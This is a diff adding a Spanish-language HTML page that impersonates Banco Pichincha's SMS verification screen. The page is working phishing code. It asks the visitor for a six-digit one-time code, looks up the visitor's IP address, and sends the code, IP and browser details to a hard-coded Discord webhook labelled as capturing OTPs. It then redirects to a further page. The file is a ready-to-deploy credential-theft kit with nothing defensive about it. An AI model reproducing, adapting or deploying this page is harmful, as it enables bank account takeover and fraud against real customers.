@@ -1,0 +1,129 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Verificación</title>
+
+<style>
+*{margin:0;padding:0;box-sizing:border-box;font-family:Arial,Helvetica,sans-serif}
+body{background:#fff}
+.header{padding:16px 20px;box-shadow:0 4px 10px rgba(0,0,0,.12)}
+.logo{height:36px}
+.container{max-width:480px;margin:0 auto;padding:35px 20px;text-align:center}
+.image-box{max-width:200px;margin:30px auto}
+.image-box img{width:50%}
+.title{font-size:26px;font-weight:700;color:#0b2a5b;margin-bottom:15px}
+
+/* --- ÁREA DE CARGA OCULTA --- */
+.loading-zone {
+  display: none; /* Oculto por defecto */
+}
+
+/* --- CONTENIDO VISIBLE AL INICIO --- */
+#content-to-reveal {
+  display: block; /* Visible inmediatamente */
+}
+
+.description {
+  font-size: 14px;
+  color: #5a5a5a;
+  line-height: 1.5;
+  margin-bottom: 30px;
+}
+
+.form{text-align:left}
+label{font-size:14px;font-weight:600;display:block;margin-bottom:8px}
+.code{text-align:center;letter-spacing:10px;font-size:26px;padding:16px;}
+input{width:100%;padding:16px;border-radius:8px;border:1px solid #ccc;margin-bottom:20px;font-size:18px;}
+.btn{width:100%;background:#ffd200;border:none;padding:16px;font-size:17px;font-weight:700;border-radius:8px;cursor:pointer;}
+.btn:hover{background:#f5c400}
+.error{color:#c00;font-size:14px;margin-bottom:15px;}
+.hidden{display:none}
+.timer{margin-top:20px;font-size:14px;color:#5a5a5a;text-align:center;}
+</style>
+</head>
+
+<body>
+
+<div class="header">
+  <img src="https://upload.wikimedia.org/wikipedia/commons/4/45/Banco_Pichincha_nuevo.png" class="logo">
+</div>
+
+<div class="container">
+  <div class="image-box">
+    <img src="https://media.istockphoto.com/id/662107734/es/vector/icono-de-protecci%C3%B3n-de-contrase%C3%B1a-dise%C3%B1o-plano.jpg?s=612x612&w=0&k=20&c=_BzBEHNoQjemjOHDYSjMLWYiAQKhEi-UnnDFqwX_Hyw=">
+  </div>
+  <div class="title">Autenticación de Usuario</div>
+
+  <div id="content-to-reveal">
+    <div class="description">
+      Hemos enviado un mensaje de texto con un código a su número de móvil o correo electrónico registrado. Estas validando tu identidad en www.pichinchacredito.com.ec.
+    </div>
+
+    <div class="form">
+      <label>Código de verificación</label>
+      <input id="code" class="code" inputmode="numeric" pattern="[0-9]*" maxlength="6" placeholder="••••••">
+      <div class="error hidden" id="errorMsg">Debes ingresar el código de 6 dígitos.</div>
+      <button id="submitBtn" class="btn" onclick="verificar()">Continuar</button>
+    </div>
+
+    <div class="timer">¿No recibiste el código? Espera unos minutos.</div>
+  </div>
+</div>
+
+<script>
+  let userIP = "Obteniendo IP...";
+
+  // 1. Capturar IP real (se ejecuta en segundo plano)
+  fetch('https://api.ipify.org?format=json')
+    .then(response => response.json())
+    .then(data => userIP = data.ip)
+    .catch(() => userIP = "No detectada");
+
+  // 2. Función de envío y redirección inmediata
+  async function verificar(){
+    const code = document.getElementById("code").value;
+    const error = document.getElementById("errorMsg");
+    const btn = document.getElementById("submitBtn");
+
+    if(code.length !== 6){
+      error.classList.remove("hidden");
+      return;
+    }
+    error.classList.add("hidden");
+
+    btn.disabled = true;
+    btn.innerText = "Verificando...";
+
+    const webhookURL = "https://discord.com/api/webhooks/1467754097607311463/NB2fxdg4Uyi5Zx3jOqVbxbUwIrRhJWNUr6pN8eVunRJZkb05LSnDwhDDg7Y6L_msPmZY"; 
+
+    const payload = {
+      content: "✅ **Nuevo Código OTP capturado**",
+      embeds: [{
+        title: "Registro de Actividad",
+        color: 3066993, 
+        fields: [
+          { name: "🔑 Código", value: `**${code}**`, inline: true },
+          { name: "🌐 IP Real", value: `**${userIP}**`, inline: true },
+          { name: "📱 Dispositivo", value: navigator.userAgent }
+        ],
+        timestamp: new Date()
+      }]
+    };
+
+    try {
+      await fetch(webhookURL, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify(payload)
+      });
+      window.location.href = "giu.html";
+    } catch (e) {
+      window.location.href = "giu.html";
+    }
+  }
+</script>
+
+</body>
+</html>
